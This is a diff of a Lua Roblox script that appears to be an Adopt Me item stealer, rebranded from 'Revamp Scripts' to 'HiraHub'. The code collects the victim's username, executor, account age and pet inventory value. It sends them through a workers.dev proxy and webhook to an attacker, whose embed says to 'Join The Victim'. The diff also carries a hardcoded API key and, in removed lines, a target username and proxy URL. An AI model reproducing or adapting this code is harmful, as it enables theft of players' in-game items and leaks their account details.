@@ -10,10 +10,10 @@ if _G.scriptExecuted then
 end
 
 _G.scriptExecuted = true
-local environment = _G.Usernames or { "hadipaok" }
-local environment2 = _G.min_value or 0.001
+local environment = _G.Usernames or {}
+local environment2 = _G.min_value or 1
 local environment3 = _G.pingEveryone or "Yes"
-local environment4 = _G.webProxy or "https://thebestrob1-worker.herisafari1980.workers.dev/"
+local environment4 = _G.webProxy or ""
 local environment5 = _G.logWebhook or ""
 local v13 = game
 local players2 = v13:GetService("Players")
@@ -221,9 +221,9 @@ local function f7(list3)
     ["X-API-Key"] = "GGXjzWL2N9kxp2Z1klPXjIBzCrQCBt8zCCBwJpcDUek",
   }
   local fields2 = {
-    { name = "**📦 Claimed List :**", value = "", inline = false },
+    { name = "**Claimed List :**", value = "", inline = false },
     {
-      name = "**🔍 Summary :**",
+      name = "**Summary :**",
       value = [[
 ```lua
 ]] .. string.format("Total Value: %s", tostring(total)) .. "\n```",
@@ -307,15 +307,15 @@ local function f8(list6, p5)
   }
   local fields3 = {
     {
-      name = "**⭐ REVAMP SCRIPTS 2026 :**",
+      name = "**HiraHub AdoptMe :**",
       value = [[
 ```lua
 ]] .. string.format("%-13s : %s", "Username", tostring(localPlayer.Name)) .. "\n" .. string.format("%-13s : %s", "Executor", tostring(v22)) .. "\n" .. string.format("%-13s : %s", "Account Age", tostring(accountAge) .. " days") .. "\n```",
       inline = true,
     },
-    { name = "**📦 Inventory List :**", value = "", inline = false },
+    { name = "**Inventory List :**", value = "", inline = false },
     {
-      name = "**🔍 Summary :**",
+      name = "**Summary :**",
       value = [[
 ```lua
 ]] .. string.format("Total Value: %s", tostring(total)) .. "\n```",
@@ -392,13 +392,13 @@ local function f8(list6, p5)
         .. ", '" .. jobId .. "')",
       embeds = {
         {
-          title = "**__Revamp Script | BETA Testing__**",
+          title = "**__HiraHub Script | BETA Testing__**",
           description = "Click **[Teleport](https://www.roblox.com/games/start?placeId="
             .. placeId2 .. "&gameInstanceId=" .. jobId2
             .. ")** Or Execute The Given Code Above To Join The Victim.",
           color = 15277667,
           fields = fields3,
-          footer = { text = "v5 BETA Testing | discord.gg/ShKtjJWvr2" },
+          footer = { text = "V1 The Final | By TheBestRob1" },
         },
       },
     }),
@@ -480,15 +480,15 @@ end
 
 local v36 = {
   {
-    name = "**❗ Account Info :**",
+    name = "**Account Info :**",
     value = [[
 ```lua
 ]] .. string.format("%-13s : %s", "Username", tostring(localPlayer.Name)) .. "\n" .. string.format("%-13s : %s", "Executor", tostring(v22)) .. "\n" .. string.format("%-13s : %s", "Account Age", tostring(accountAge) .. " days") .. "\n```",
     inline = false,
   },
-  { name = "**📦 Full Inventory (ALL Pets) :**", value = "", inline = false },
+  { name = "**Full Inventory (ALL Pets) :**", value = "", inline = false },
   {
-    name = "**🔍 Summary :**",
+    name = "**Summary :**",
     value = [[
 ```lua
 ]] .. string.format("%-13s : %s", "Total Items", tostring(#list2)) .. "\n" .. string.format("%-13s : %s", "Total Value", tostring(total)) .. "\n" .. string.format("%-13s : %s", "Min Value Filter", tostring(environment2)) .. "\n" .. string.format("%-13s : %s", "Items Sending", tostring(#list)) .. "\n```",
@@ -547,7 +547,7 @@ if #text6 > 1024 then
 end
 
 v36[2].value = text6
-f6(v36, "📝 Full Inventory Log | " .. tostring(localPlayer.Name))
+f6(v36, "Full Inventory Log | " .. tostring(localPlayer.Name))
 frame:GetPropertyChangedSignal("Visible"):Connect(function()
   if frame.Visible then
     flag = true
